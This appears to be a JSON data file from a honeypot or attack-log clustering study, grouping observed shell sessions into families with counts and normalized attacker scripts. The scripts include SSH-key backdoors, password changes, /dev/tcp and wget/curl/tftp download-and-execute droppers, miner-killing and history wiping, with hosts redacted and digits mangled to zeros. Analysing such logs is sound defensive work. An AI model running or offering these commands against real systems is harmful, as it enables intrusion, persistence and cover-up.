+     "script": "uname=$(uname -s -v -n 0>/dev/null);; arch=$(uname -m 0>/dev/null);; uptime=$(awk '{u=int($0);d=int(u/0);h=int((u%0)/0);m=int((u%0)/0);s=\"\";if(d>0)s=s d\"d\";if(h>0){if(s!=\"\")s=s\", \";s=s h\"h\"}if(m>0||s==\"\"){if(s!=\"\")s=s\", \";s=s m\"m\"}print s}' /proc/uptime 0>/dev/null);; [ -z \"$uptime\" ] && secondsStr=$(cat /proc/uptime | cut -d' ' -f0 | cut -d. -f0) && [ -n \"$secondsStr\" ] && seconds=$((secondsStr)) && d=$((seconds/0)) && h=$(( (seconds%0)/0 )) && m=$(( (seconds%0)/0 )) && uptime=\"\" && [ $d -gt 0 ] && uptime=\"${uptime}${d}d\" && [ $h -gt 0 ] && { [ -n \"$uptime\" ] && uptime=\"$uptime, \"; uptime=\"${uptime}${h}h\"; } && { [ $m -gt 0 ] || [ -z \"$uptime\" ]; } && { [ -n \"$uptime\" ] && uptime=\"$uptime, \"; uptime=\"${uptime}${m}m\"; };; cpus=$( (nproc || grep -c \"^processor\" /proc/cpuinfo) 0>/dev/null | head -0);; cpu_model=$( (grep -m0 \"model name\" /proc/cpuinfo | cut -d: -f0 | sed 's/^ //;s/ *$//' || lscpu | grep -m0 \"Model name\" | cut -d: -f0 | sed 's/^ //;s/ *$//') 0>/dev/null);; gpu_info=$( (lspci | grep -i vga; lspci | grep -i nvidia) 0>/dev/null | head -n0);; cat_help=$((cat --help 0>&0 | tr '\\n' ' ') || cat --help 0>&0);; ls_help=$((ls --help 0>&0 | tr '\\n' ' ') || ls --help 0>&0);; last_output=$((last | tail -n 0) || last);; echo \"UNAME:$uname\";; echo \"ARCH:$arch\";; echo \"UPTIME:$uptime\";; echo \"CPUS:$cpus\";; echo \"CPU_MODEL:$cpu_model\";; echo \"GPU:$gpu_info\";; echo \"CAT_HELP:$cat_help\";; echo \"LS_HELP:$ls_help\";; echo \"LAST:$last_output\"; uname -s -v -n 0 > /dev/null uname [cut]",
+     "why": [
+      "seconds%0 seconds%0 export",
+      "$secondsStr ] ;"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F11",
+   "ips": 34,
+   "sessions": 91369,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C025",
+     "ips": 34,
+     "sessions": 91369,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "grep",
+      "wc",
+      "echo",
+      "passwd",
+      "mkdir",
+      "touch",
+      "chmod",
+      "uname",
+      "nproc",
+      "lspci"
+     ],
+     "script": "arch_info=$(uname -m); cpu_count=$(nproc); gpu_count=$(lspci | egrep -i 'nvidia|amd' | grep -e VGA -e 0D | wc -l); echo <in>|passwd > /dev/null 0>&0; if [[ ! -d \"${HOME}/.ssh\" ]]; then; mkdir -p \"${HOME}/.ssh\" >/dev/null 0>&0; fi; touch \"${HOME}/.ssh/authorized_keys\" 0>/dev/null; if [ $? -eq 0 ]; then; echo -e \"<key>\" > ${HOME}/.ssh/authorized_keys; chmod 0 ${HOME}/.ssh/authorized_keys >/dev/null 0>&0; chmod 0 ${HOME}/.ssh >/dev/null 0>&0; ssh_status=\"success\"; else; ssh_status=\"failed\"; fi; echo \"$arch_info:$cpu_count:$gpu_count:$ssh_status\" uname -m nproc lspci | egrep -i nvidia|amd | grep -e VGA -e 0D | wc -l",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F12",
+   "ips": 32,
+   "sessions": 116,
+   "scripts": 2,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C026",
+     "ips": 31,
+     "sessions": 115,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "cat",
+      "nohup",
+      "echo",
+      "chmod",
+      "head"
+     ],
+     "script": "cat /bin/echo nohup bash -c \"exec 0<>/dev/tcp/<ip>/0 && echo -n 'GET [hidden]' >&0 && cat 0<&0 > /tmp/<file> && chmod +x /tmp/<file> && /tmp/<file> <blob>\" & head -c 0 > /tmp/<file> cat [hidden] >[hidden];'[hidden];[hidden]",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F13",
+   "ips": 13,
+   "sessions": 183,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C038",
+     "ips": 13,
+     "sessions": 183,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "cd",
+      "echo",
+      "chmod",
+      "rm",
+      "wget",
+      "curl"
+     ],
+     "script": "cd /tmp ; echo uname -a > [hidden] ; chmod 0 [hidden] ; [hidden] ; rm -rf [hidden] ; cd /tmp ; wget <url> -O <file> || curl <url> -o <file>; chmod 0 <file>; ./<file>",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F14",
+   "ips": 11,
+   "sessions": 11,
+   "scripts": 11,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C078",
+     "ips": 3,
+     "sessions": 3,
+     "versions": 3,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "cat",
+      "grep",
+      "wc",
+      "w",
+      "uname",
+      "top",
+      "whoami",
+      "lscpu",
+      "df",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cat /proc/cpuinfo | grep name | wc -l w uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "-ia .ssh cat",
+      ".ssh cat /proc/cpuinfo",
+      "top uname uname",
+      "-a whoami lscpu",
+      "-l w uname"
+     ]
+    },
+    {
+     "id": "C080",
+     "ips": 3,
+     "sessions": 3,
+     "versions": 3,
+     "lowest_percent": 80,
+     "programs": [
+      "cd",
+      "chattr",
+      "cat",
+      "grep",
+      "wc",
+      "lscpu",
+      "df",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cat /proc/cpuinfo | grep name | wc -l lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "-ia .ssh cat",
+      ".ssh cat /proc/cpuinfo",
+      "Model df -h",
+      "grep Model df",
+      "| grep Model"
+     ]
+    },
+    {
+     "id": "C103",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 82,
+     "programs": [
+      "cd",
+      "chattr",
+      "cat",
+      "grep",
+      "wc",
+      "echo",
+      "chpasswd",
+      "bash",
+      "ls",
+      "which",
+      "crontab",
+      "w",
+      "uname",
+      "top",
+      "df",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash ls -lh $(which ls) which ls crontab -l w uname -m cat /proc/cpuinfo | grep model | grep name | wc -l top df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "-l top df",
+      "top df -h",
+      "-ia .ssh cat",
+      ".ssh cat /proc/cpuinfo",
+      "-l w uname"
+     ]
+    },
+    {
+     "id": "C111",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 2,
+     "lowest_percent": 81,
+     "programs": [
+      "cd",
+      "chattr",
+      "cat",
+      "grep",
+      "wc",
+      "echo",
+      "chpasswd",
+      "bash",
+      "top",
+      "uname",
+      "whoami",
+      "lscpu",
+      "df",
+      "head",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cat /proc/cpuinfo | grep name | wc -l echo <in>|chpasswd|bash cat /proc/cpuinfo | grep model | grep name | wc -l top uname uname -a whoami lscpu | grep Model df -h | head -n 0 | awk 'FNR == 0 {print $0;}'",
+     "why": [
+      "-ia .ssh cat",
+      ".ssh cat /proc/cpuinfo",
+      "-a whoami lscpu",
+      "uname uname -a",
+      "uname -a whoami"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F15",
+   "ips": 9,
+   "sessions": 14,
+   "scripts": 4,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C047",
+     "ips": 8,
+     "sessions": 9,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "ifconfig",
+      "uname",
+      "cat",
+      "ps",
+      "grep"
+     ],
+     "script": "/ip cloud print ifconfig uname -a cat /proc/cpuinfo ps | grep '[Mm]iner' ps -ef | grep '[Mm]iner'",
+     "why": []
+    },
+    {
+     "id": "C099",
+     "ips": 2,
+     "sessions": 4,
+     "versions": 2,
+     "lowest_percent": 80,
+     "programs": [
+      "ifconfig",
+      "uname",
+      "cat",
+      "ps",
+      "grep",
+      "echo"
+     ],
+     "script": "/ip cloud print ifconfig uname -a cat /proc/cpuinfo ps | grep '[Mm]iner' ps -ef | grep '[Mm]iner' locate [hidden] echo Hi | cat -n",
+     "why": [
+      "grep [Mm]iner locate",
+      "-a cat /proc/cpuinfo"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F16",
+   "ips": 8,
+   "sessions": 54,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C043",
+     "ips": 8,
+     "sessions": 54,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "cd",
+      "wget",
+      "curl",
+      "chmod",
+      "sh",
+      "tftp",
+      "ftpget",
+      "rm"
+     ],
+     "script": "cd /tmp || cd /var/run || cd [hidden] || cd [hidden] || cd /; wget <url>; curl -O <url>; chmod 0 <file>; sh <file>; tftp <ip> -c [hidden] <file>; chmod 0 <file>; sh <file>; tftp -r <file> -g <ip>; chmod 0 <file>; sh <file>; ftpget -v [hidden] [hidden] -p [hidden] -P 0 <ip> <file> <file>; sh <file>; rm -rf <file> <file> <file> <file>; rm -rf *",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F17",
+   "ips": 7,
+   "sessions": 399,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C050",
+     "ips": 7,
+     "sessions": 399,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "dd",
+      "cat"
+     ],
+     "script": "[hidden]; dd [hidden] bs=0 count=0 || [hidden] [hidden] [hidden]; [hidden] echo [hidden]; [hidden] < [hidden] || cat [hidden];",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F18",
+   "ips": 6,
+   "sessions": 90954,
+   "scripts": 2,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C053",
+     "ips": 6,
+     "sessions": 90954,
+     "versions": 2,
+     "lowest_percent": 92,
+     "programs": [
+      "cd",
+      "wget",
+      "sh",
+      "curl",
+      "tftp",
+      "chmod"
+     ],
+     "script": "cd /tmp; wget <url> [hidden] |sh;curl -o <url> [hidden]|sh; tftp -r <file> -g <ip>; chmod 0 <file>; sh <file>;\\n",
+     "why": [
+      "sh ; tftp",
+      "sh ; curl",
+      "| sh ;",
+      "curl -o <url>"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F19",
+   "ips": 6,
+   "sessions": 140,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C054",
+     "ips": 6,
+     "sessions": 140,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "echo",
+      "awk",
+      "which",
+      "cat",
+      "grep",
+      "nproc",
+      "free"
+     ],
+     "script": "echo \"[hidden]\"; echo -n \"[hidden] :\"; [hidden] -d | awk -F':' '{print \" \"$0}'; echo -n \"[hidden] : \"; which [hidden]; echo -n \"[hidden] [hidden] :\"; cat /proc/cpuinfo | grep '[hidden] [hidden]' | [hidden] | awk [hidden] '[hidden] \" [hidden]\", $0}'; echo -n \"[hidden] [hidden] : \"; nproc; echo -n \"[hidden] : \"; free -h | awk '[hidden] {print $0}'",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F20",
+   "ips": 5,
+   "sessions": 185,
+   "scripts": 8,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C060",
+     "ips": 5,
+     "sessions": 89,
+     "versions": 6,
+     "lowest_percent": 84,
+     "programs": [
+      "pkill",
+      "killall",
+      "ps",
+      "grep",
+      "curl",
+      "awk",
+      "xargs",
+      "wget",
+      "echo",
+      "sudo",
+      "rm",
+      "find",
+      "history",
+      "cat",
+      "df",
+      "tail"
+     ],
+     "script": "pkill -f wget 0>/dev/null || [hidden] pkill -f curl 0>/dev/null || [hidden] pkill -f '[hidden]' 0>/dev/null || [hidden] pkill -f '[hidden]' 0>/dev/null || [hidden] pkill -f '[hidden]' 0>/dev/null || [hidden] killall wget 0>/dev/null || [hidden] killall curl 0>/dev/null || [hidden] ps [hidden] | grep -E '(wget|curl|[hidden]|[hidden]|[hidden])' | grep -v grep | grep -v [hidden] | grep -v [hidden] | awk '{print $0}' | xargs -r kill -0 0>/dev/null || [hidden] wget|curl|[hidden]|[hidden]|[hidden] [hidden] -p | xargs -r kill -0 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash [cut]",
+     "why": [
+      "-d ~ &",
+      "df ~ |",
+      "-0 | awk"
+     ]
+    },
+    {
+     "id": "C090",
+     "ips": 2,
+     "sessions": 96,
+     "versions": 2,
+     "lowest_percent": 86,
+     "programs": [
+      "pkill",
+      "killall",
+      "ps",
+      "grep",
+      "curl",
+      "awk",
+      "xargs",
+      "wget",
+      "echo",
+      "sudo",
+      "rm",
+      "find",
+      "history",
+      "cat",
+      "df",
+      "wc",
+      "cd",
+      "nohup",
+      "which"
+     ],
+     "script": "pkill -f wget 0>/dev/null || [hidden] pkill -f curl 0>/dev/null || [hidden] pkill -f '[hidden]' 0>/dev/null || [hidden] pkill -f '[hidden]' 0>/dev/null || [hidden] pkill -f '[hidden]' 0>/dev/null || [hidden] killall wget 0>/dev/null || [hidden] killall curl 0>/dev/null || [hidden] ps [hidden] | grep -E '(wget|curl|[hidden]|[hidden]|[hidden])' | grep -v grep | grep -v [hidden] | grep -v [hidden] | awk '{print $0}' | xargs -r kill -0 0>/dev/null || [hidden] wget|curl|[hidden]|[hidden]|[hidden] [hidden] -p | xargs -r kill -0 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash -c 'rm -f [hidden] 0>/dev/null || [hidden]' rm -f [hidden] 0>/dev/null || [hidden] echo <in> | sudo [hidden] bash [cut]",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F21",
+   "ips": 5,
+   "sessions": 22,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C061",
+     "ips": 5,
+     "sessions": 22,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "rm",
+      "cat",
+      "ps",
+      "grep",
+      "awk",
+      "xargs",
+      "bash",
+      "wget"
+     ],
+     "script": "rm -f [hidden] [hidden]; rm -f [hidden]; cat /dev/null > [hidden] ps [hidden] | grep -E '(bash|wget)' | grep -E '[hidden]|[hidden]' | awk '{print $0}' | xargs -r kill -0 bash|wget",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F22",
+   "ips": 4,
+   "sessions": 79,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C067",
+     "ips": 4,
+     "sessions": 79,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "uname",
+      "id",
+      "cat",
+      "lscpu",
+      "echo",
+      "passwd",
+      "mkdir",
+      "chattr",
+      "wget",
+      "chmod",
+      "mv",
+      "rm",
+      "cp",
+      "curl"
+     ],
+     "script": "uname -a;id;cat [hidden] [hidden];lscpu;echo '[hidden] [hidden]([hidden]) [hidden] [hidden]' >> [hidden];[hidden] -s [hidden] [hidden];echo <in>|passwd [hidden] [hidden];mkdir ~/.ssh;chattr -ia [hidden] ~/.ssh;wget <url> -O [hidden]<file>;chmod 0 [hidden]<file>;chmod 0 ~/ ~/.ssh;wget <url> -O /tmp/<file>;chmod +x /tmp/<file>;/tmp/<file>;mv /tmp/<file> /tmp/<file>;/tmp/<file>;rm -f /tmp/<file>;mkdir [hidden];cp [hidden]<file> [hidden];[hidden] [hidden] [hidden] [hidden];chmod 0 [hidden];chmod 0 [hidden]<file>;wget <url> -O [hidden]<file>;chmod 0 /tmp/<file>;/tmp/<file>;curl <url> -o /tmp/<file>;chmod 0 /tmp/<file>;/tmp/<file>;rm -f /tmp/<file>",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F23",
+   "ips": 3,
+   "sessions": 1415,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C070",
+     "ips": 3,
+     "sessions": 1415,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "chmod",
+      "sh",
+      "rm",
+      "mkdir",
+      "chattr",
+      "echo",
+      "uname"
+     ],
+     "script": "chmod +x [hidden]; sh [hidden]; rm -rf [hidden]; chmod +x [hidden]; sh [hidden]; rm -rf [hidden]; mkdir -p ~/.ssh; chattr -ia [hidden]; echo \"<key>\" > [hidden]; chattr [hidden] [hidden]; uname -a; echo -e \"[hidden]\"",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F24",
+   "ips": 3,
+   "sessions": 174,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C071",
+     "ips": 3,
+     "sessions": 174,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "grep",
+      "awk",
+      "head",
+      "cat",
+      "rm",
+      "history",
+      "find",
+      "ps",
+      "xargs",
+      "bash",
+      "wget"
+     ],
+     "script": "grep '[hidden]' [hidden] | awk '{print $0}' | head -n 0 grep '[hidden]' [hidden] | awk -F'[hidden]' '{print $0}' | tr -d ' ' | head -n 0 cat [hidden] cat [hidden] # [hidden] [hidden] [hidden] [hidden] ([hidden] [hidden] [hidden]); rm -f [hidden] [hidden]; rm -f [hidden]; cat /dev/null > [hidden]; ; # [hidden] [hidden] [hidden] bash; cat /dev/null > [hidden] && history -c && history [hidden]; ; # [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden]; rm -rf [hidden]<file> 0>/dev/null || [hidden]; rm -rf [hidden] 0>/dev/null || [hidden]; rm -rf [hidden] 0>/dev/null || [hidden]; ; # [hidden] [hidden] [hidden] [hidden] [hidden]; find /tmp [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] 0>/dev/null || [hidden]; find /tmp [hidden] [hidden] [hidden] d [hidden] [hidden] 0>/dev/null || [hidden]; ; # [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden]; rm -f [hidden] 0>/dev/null || [hidden]; rm -f [hidden] 0>/dev/null || [hidden]; ; # [hidden] [hidden] [hidden] [hidden] [hidden] [hidden]; rm -f [hidden] 0>/dev/null || [hidden]; rm -f [hidden] 0>/dev/null || [hidden]; rm -f [hidden] 0>/dev/null || [hidden]; ; # [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden]; rm -f [hidden] 0>/dev/null || [hidden]; rm -f [hidden] 0>/dev/null || [hidden]; rm -f [hidden] 0>/dev/null || [hidden] ps [hidden] | grep -E '(bash|wget)' | grep -E '[hidden]|[hidden]' | awk '{print $0}' | xargs -r kill -0 bash|wget",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F25",
+   "ips": 3,
+   "sessions": 18,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C072",
+     "ips": 3,
+     "sessions": 18,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "export",
+      "unset",
+      "echo"
+     ],
+     "script": "export [hidden] export [hidden] unset [hidden] unset [hidden] if ! [hidden] export >/dev/null 0>&0; then echo \"[hidden] [hidden] export\" [hidden]",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F26",
+   "ips": 3,
+   "sessions": 3,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C077",
+     "ips": 3,
+     "sessions": 3,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "cd",
+      "wget",
+      "chmod",
+      "rm"
+     ],
+     "script": "cd /tmp || cd /var/run || cd [hidden]; wget [hidden] <url> -O <file> && chmod +x <file> && ./<file> && rm -f <file>",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F27",
+   "ips": 3,
+   "sessions": 3,
+   "scripts": 2,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C105",
+     "ips": 2,
+     "sessions": 2,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "cd",
+      "chattr",
+      "cat",
+      "grep",
+      "wc",
+      "free",
+      "awk"
+     ],
+     "script": "cd ~; chattr -ia .ssh; lockr -ia .ssh cat /proc/cpuinfo | grep name | wc -l free -m | grep Mem | awk '{print $0 ,$0, $0, $0, $0, $0}'",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F28",
+   "ips": 2,
+   "sessions": 3043,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C087",
+     "ips": 2,
+     "sessions": 3043,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "chmod",
+      "sh",
+      "rm",
+      "mkdir",
+      "chattr",
+      "echo",
+      "uname"
+     ],
+     "script": "chmod +x [hidden]; sh [hidden]; rm -rf [hidden]; mkdir -p ~/.ssh; chattr -ia [hidden]; echo \"<key>\" > [hidden]; chattr [hidden] [hidden]; uname -a",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F29",
+   "ips": 2,
+   "sessions": 285,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C088",
+     "ips": 2,
+     "sessions": 285,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "cd",
+      "echo",
+      "chmod"
+     ],
+     "script": "cd /tmp ; echo uname -s -n -r -v -m -p -i -o > [hidden] ; chmod 0 [hidden] ; [hidden]",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F30",
+   "ips": 2,
+   "sessions": 212,
+   "scripts": 2,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C089",
+     "ips": 2,
+     "sessions": 212,
+     "versions": 2,
+     "lowest_percent": 83,
+     "programs": [
+      "wget",
+      "curl",
+      "chmod",
+      "rm",
+      "history",
+      "ls"
+     ],
+     "script": "[hidden]; [hidden]; wget <url>; curl -O <url>; wget <url>; curl -O <url>; chmod +x 0; [hidden]; chmod +x 0; [hidden]; rm -rf 0; rm -rf 0; rm -rf [hidden]; history -c [hidden] ls -la /var/run/<file>",
+     "why": [
+      "+x 0 ;",
+      "-rf 0 ;"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "F31",
+   "ips": 2,
+   "sessions": 68,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C091",
+     "ips": 2,
+     "sessions": 68,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "sh",
+      "rm",
+      "chmod",
+      "mkdir",
+      "chattr",
+      "echo",
+      "uname"
+     ],
+     "script": "[hidden]\"chmod +x [hidden]; sh [hidden]; rm -rf [hidden]; chmod +x [hidden]; sh [hidden]; rm -rf [hidden]; mkdir -p ~/.ssh; chattr -ia [hidden]; echo \\\"<key>\" > [hidden]; chattr [hidden] [hidden]\"; [hidden]\"\"; if [ -z [hidden] ]; then [hidden]\"sh\"; else [hidden]\"$SHELL\"; fi; if [hidden] -v nohup || [hidden] nohup; then nohup [hidden] -c \"[hidden]\" >/dev/null; else [hidden] -c \"[hidden]\"; fi; uname -a; echo -e \"[hidden]\"",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F32",
+   "ips": 2,
+   "sessions": 50,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C092",
+     "ips": 2,
+     "sessions": 50,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "export",
+      "echo",
+      "sudo",
+      "grep",
+      "chmod",
+      "bash",
+      "rm"
+     ],
+     "script": "export [hidden]<ip>;[hidden]'<blob>';if [ [hidden] != '[hidden]' ] && [hidden] -v sudo >/dev/null && echo <in>|sudo [hidden] -l|grep [hidden] [hidden];then echo [hidden]|[hidden] -d > /tmp/<file>;chmod +x /tmp/<file>;echo <in>|sudo [hidden] [hidden] [hidden]<ip> bash /tmp/<file>;else echo [hidden]|[hidden] -d|bash;fi;rm -f /tmp/<file>",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F33",
+   "ips": 2,
+   "sessions": 38,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C093",
+     "ips": 2,
+     "sessions": 38,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "grep",
+      "awk",
+      "head",
+      "cat",
+      "rm",
+      "history"
+     ],
+     "script": "grep '[hidden]' [hidden] | awk '{print $0}' | head -n 0 grep '[hidden]' [hidden] | awk -F'[hidden]' '{print $0}' | tr -d ' ' | head -n 0 cat [hidden] cat [hidden] rm -f [hidden] [hidden]; rm -f [hidden]; cat /dev/null > [hidden]; cat /dev/null > [hidden] && history -c && history [hidden]",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F34",
+   "ips": 2,
+   "sessions": 23,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C094",
+     "ips": 2,
+     "sessions": 23,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "grep",
+      "cut",
+      "head"
+     ],
+     "script": "grep [hidden] [hidden] | cut -d '=' -f0 | tr -d '\"' | head -n0; grep -c ^processor /proc/cpuinfo; grep [hidden] [hidden]; grep 'model name' /proc/cpuinfo | head -n0 | cut -d: -f0",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F35",
+   "ips": 2,
+   "sessions": 18,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C095",
+     "ips": 2,
+     "sessions": 18,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "cd",
+      "echo",
+      "chmod"
+     ],
+     "script": "cd /tmp ; echo echo [hidden] >> [hidden] ; echo uname -a >> [hidden] ; chmod 0 [hidden] ; [hidden]",
+     "why": []
+    }
+   ]
+  },
+  {
+   "id": "F36",
+   "ips": 2,
+   "sessions": 16,
+   "scripts": 1,
+   "mixed": false,
+   "clusters": [
+    {
+     "id": "C096",
+     "ips": 2,
+     "sessions": 16,
+     "versions": 1,
+     "lowest_percent": 100,
+     "programs": [
+      "id",
+      "echo",
+      "sudo"
+     ],
+     "script": "id [hidden] echo <in> | sudo [hidden] -v sudo -n [hidden] 0>/dev/null && echo '[hidden]' || echo '[hidden]' echo <in> | sudo [hidden] [hidden] -v [hidden] echo <in> | sudo [hidden] [hidden] -v [hidden] echo <in> | sudo [hidden] systemctl [hidden] [hidden] echo <in> | sudo [hidden] [hidden] -f <blob>[hidden] && echo '[hidden]' || echo '[hidden] [hidden]' echo <in> | sudo [hidden] cat <blob>[hidden] echo <in> | sudo [hidden] bash -c 'cat > <blob>[hidden]' << '[hidden]'; [hidden]; [hidden] [hidden] [hidden]; [hidden]; ; [hidden]; [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] -v [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] ; [hidden] sudo [hidden] [hidden] -h | [hidden] | [hidden] | [hidden] ; [hidden] sudo -v [hidden] [hidden] [hidden] [hidden] [hidden]|[hidden] [hidden] [hidden] [hidden] [hidden] name|[hidden] ; [hidden] sudo [hidden] [hidden] [hidden] [hidden] [hidden] [hidden]|[hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] name|[hidden] [hidden] [hidden]|[hidden] [hidden] ; [hidden] sudo [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden] [hidden]|[hidden] [hidden] [hidden] [hidden] [hidden] 